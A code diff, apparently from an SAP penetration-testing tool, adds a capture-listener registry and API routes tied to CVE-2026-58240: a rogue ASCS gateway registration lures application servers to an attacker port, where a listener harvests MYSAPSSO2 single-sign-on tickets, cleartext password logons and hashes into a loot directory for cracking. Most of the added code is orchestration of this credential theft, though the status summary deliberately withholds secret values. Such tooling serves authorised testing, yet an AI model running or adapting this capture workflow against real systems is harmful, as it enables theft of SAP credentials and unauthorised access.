@@ -4662,6 +4662,118 @@ READ_ONLY_SAFE = frozenset({
 })
 
 
+# ------------------------------------------------------------------
+# ASCS_GW credential-capture listener registry (CVE-2026-58240).
+# A rogue ASCS gateway registration advertises an attacker host:port;
+# application servers that follow the poisoned trust entry connect
+# there.  AscsGwCaptureListener receives those connections and extracts
+# MYSAPSSO2 tickets / password logons / hashes.  One listener per SID.
+# ------------------------------------------------------------------
+_ascs_gw_listeners = {}
+_ascs_gw_listeners_lock = threading.Lock()
+
+
+def _ascs_gw_listener_get(sid: str):
+    with _ascs_gw_listeners_lock:
+        return _ascs_gw_listeners.get(sid)
+
+
+def _ascs_gw_listener_put(sid: str, listener):
+    with _ascs_gw_listeners_lock:
+        _ascs_gw_listeners[sid] = listener
+
+
+def _ascs_gw_listener_pop(sid: str):
+    with _ascs_gw_listeners_lock:
+        return _ascs_gw_listeners.pop(sid, None)
+
+
+def _ascs_gw_start_capture(sid: str, bind_port: int, state=None,
+                            bind_host: str = "0.0.0.0"):
+    """Start (or reuse) the ASCS_GW capture listener for *sid*.
+
+    Returns ``(listener, started, error)``.  ``started`` is False when an
+    existing listener on the same port was reused.  Never raises — a bind
+    failure (e.g. port already in use by something else) comes back as
+    ``(None, False, "<reason>")`` so the caller can still fire the write.
+    """
+    existing = _ascs_gw_listener_get(sid)
+    if existing is not None and getattr(existing, "bind_port", None) == bind_port:
+        return existing, False, ""
+    if existing is not None:
+        # A listener on a different port is live — stop it before rebinding.
+        try:
+            existing.stop()
+        except Exception:
+            pass
+        _ascs_gw_listener_pop(sid)
+    try:
+        from sap_ascs_gw_listener import AscsGwCaptureListener
+    except Exception as e:  # pragma: no cover - import guard
+        return None, False, f"import: {type(e).__name__}: {e}"
+    try:
+        lst = AscsGwCaptureListener(
+            bind_host=bind_host, bind_port=bind_port,
+            state=state, target_sid=sid, verbose=True).start()
+    except OSError as e:
+        return None, False, f"bind {bind_host}:{bind_port}: {e}"
+    _ascs_gw_listener_put(sid, lst)
+    return lst, True, ""
+
+
+def _ascs_gw_capture_summary(listener) -> dict:
+    """Non-secret snapshot of a listener's state for the GUI.
+
+    Deliberately omits every replayable secret — the ticket ``cookie_b64``,
+    captured cleartext passwords, and raw hash material.  Captured tickets
+    surface in the tickets panel (``track_captured_ticket``) and captured
+    credentials in the node credential list (``track_captured_credential``);
+    this summary is just counters + non-secret metadata so the operator can
+    see what arrived (hashes are written to the loot file named here)."""
+    if listener is None:
+        return {"listening": False, "bind": "", "captured_tickets": 0,
+                "raw_captures": 0, "captured_credentials": 0,
+                "captured_hashes": 0, "tickets": [], "captures": [],
+                "credentials": [], "hashes": []}
+    tickets = []
+    for ft in getattr(listener, "captured_tickets", []):
+        tickets.append({
+            "user":         getattr(ft, "user", "?"),
+            "sid":          getattr(ft, "sid", ""),
+            "client":       getattr(ft, "client", ""),
+            "validity_min": getattr(ft, "validity_min", 0),
+            "label":        getattr(ft, "label", ""),
+        })
+    # Captured password logons — username only, NEVER the password.
+    creds = [{"user": getattr(c, "username", "?"),
+              "client": getattr(c, "client", ""),
+              "kind": getattr(c, "kind", "")}
+             for c in getattr(listener, "captured_credentials", [])]
+    # Captured hashes — type / hashcat mode / loot path, NEVER the hash value.
+    hashes = [{"user": h.get("user", "?"),
+               "hash_type": h.get("hash_type", ""),
+               "hashcat_mode": h.get("hashcat_mode", 0),
+               "peer": h.get("peer", ""),
+               "loot": h.get("loot", "")}
+              for h in getattr(listener, "captured_hashes", [])]
+    captures = [{"peer": p, "bytes": n, "loot": path}
+                for (p, n, path) in getattr(listener, "raw_captures", [])]
+    return {
+        "listening":            True,
+        "bind":                 f"{listener.bind_host}:{listener.bind_port}",
+        "bind_port":            listener.bind_port,
+        "captured_tickets":     len(tickets),
+        "captured_credentials": len(creds),
+        "captured_hashes":      len(hashes),
+        "raw_captures":         len(captures),
+        "loot_dir":             getattr(listener, "loot_dir", ""),
+        "tickets":              tickets,
+        "credentials":          creds,
+        "hashes":               hashes,
+        "captures":             captures,
+    }
+
+
 def create_app(api: SAPMAPApi) -> Bottle:
     app = Bottle()
 
@@ -11860,6 +11972,61 @@ def create_app(api: SAPMAPApi) -> Bottle:
         _bg(f"{sid}:unregister_cve_58240",
              "CVE-2026-58240 rogue ASCS_GW cleanup", _run)
         return json.dumps({"status": "started"})
+
+    @app.route("/api/node/<sid>/cve_2026_58240_capture_status", method="GET")
+    def node_cve_2026_58240_capture_status(sid):
+        """Non-secret snapshot of the ASCS_GW capture listener for this
+        node: whether it is listening, where it is bound, and how many
+        forwarded frames / MYSAPSSO2 tickets it has caught.  The tickets
+        themselves land in the tickets panel via track_captured_ticket;
+        the replayable cookie is deliberately NOT echoed here."""
+        response.content_type = "application/json"
+        lst = _ascs_gw_listener_get(sid)
+        return json.dumps(_ascs_gw_capture_summary(lst))
+
+    @app.route("/api/node/<sid>/cve_2026_58240_capture_start", method="POST")
+    def node_cve_2026_58240_capture_start(sid):
+        """Stand up the ASCS_GW capture listener WITHOUT (re-)firing the
+        write — read-only w.r.t. the target (it only receives).  Useful to
+        arm capture before an external trigger, or to re-arm after a stop."""
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        bind_port = int(data.get("rogue_port")
+                        or node.cve_2026_58240_rogue_port or 31337)
+        lst, started, err = _ascs_gw_start_capture(
+            sid, bind_port, state=api.state)
+        if lst is None:
+            print(f"[-] {sid}: capture listener failed to start: {err}")
+            return json.dumps({"error": err or "listener failed to start"})
+        print(f"[*] {sid}: ASCS_GW capture listener "
+              f"{'started' if started else 'already running'} on "
+              f"0.0.0.0:{lst.bind_port} (loot → {lst.loot_dir})")
+        out = _ascs_gw_capture_summary(lst)
+        out["started"] = started
+        return json.dumps(out)
+
+    @app.route("/api/node/<sid>/cve_2026_58240_capture_stop", method="POST")
+    def node_cve_2026_58240_capture_stop(sid):
+        """Stop the ASCS_GW capture listener and report final counts."""
+        response.content_type = "application/json"
+        lst = _ascs_gw_listener_pop(sid)
+        if lst is None:
+            return json.dumps({"listening": False,
+                               "error": "no capture listener running"})
+        summ = _ascs_gw_capture_summary(lst)
+        try:
+            lst.stop()
+        except Exception:
+            pass
+        print(f"[*] {sid}: capture listener stopped — "
+              f"{summ['captured_tickets']} ticket(s), "
+              f"{summ['raw_captures']} raw frame(s)")
+        summ["listening"] = False
+        return json.dumps(summ)
+
 
     @app.route("/api/node/<sid>/check_linux_lpe", method="POST")
     @app.route("/api/node/<sid>/check_copyfail",  method="POST")  # legacy alias
